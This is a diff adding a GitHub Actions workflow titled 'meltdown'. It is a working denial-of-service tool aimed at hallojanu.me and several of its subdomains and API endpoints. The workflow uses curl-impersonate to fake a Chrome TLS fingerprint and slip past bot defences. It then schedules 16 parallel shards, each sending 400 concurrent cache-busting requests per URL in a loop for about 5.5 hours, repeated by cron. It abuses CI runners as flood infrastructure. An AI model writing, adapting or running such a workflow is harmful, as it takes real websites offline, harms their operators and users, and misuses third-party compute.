@@ -1,0 +1,40 @@
+name: meltdown
+
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '45 */5 * * *'
+
+jobs:
+  melt:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      max-parallel: 16
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16]
+    steps:
+      - uses: actions/checkout@v4
+      - name: setup curl-impersonate
+        run: |
+          sudo apt-get install -y -q libnss3 nss-plugin-pem ca-certificates >/dev/null 2>&1 || true
+          curl -sL https://github.com/lwthiker/curl-impersonate/releases/download/v0.6.1/curl-impersonate-v0.6.1.x86_64-linux-gnu.tar.gz -o ci.tar.gz
+          tar xzf ci.tar.gz
+          find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1
+          WRAP=$(find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1)
+          chmod +x "$WRAP"
+          echo "WRAP=$PWD/$WRAP" >> $GITHUB_ENV
+          "$WRAP" https://hallojanu.me/ -o /dev/null -s -w "selftest hallojanu: %{http_code}\n" --max-time 15
+          "$WRAP" https://sampaimana.hallojanu.me/ -o /dev/null -s -w "selftest sampaimana: %{http_code}\n" --max-time 15
+      - name: chrome-ja3 ssr burn all 7
+        run: |
+          ulimit -n 65535 || true
+          URLS="https://hallojanu.me/ https://sampaimana.hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/ https://sampaimana.hallojanu.me/api/cases https://hallojanu.me/api/projects"
+          END=$((SECONDS + 19800))
+          while [ $SECONDS -lt $END ]; do
+            for u in $URLS; do
+              seq 400 | xargs -P 400 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 90 &
+            done
+            wait
+            echo "[cycle done shard ${{ matrix.shard }}]"
+          done
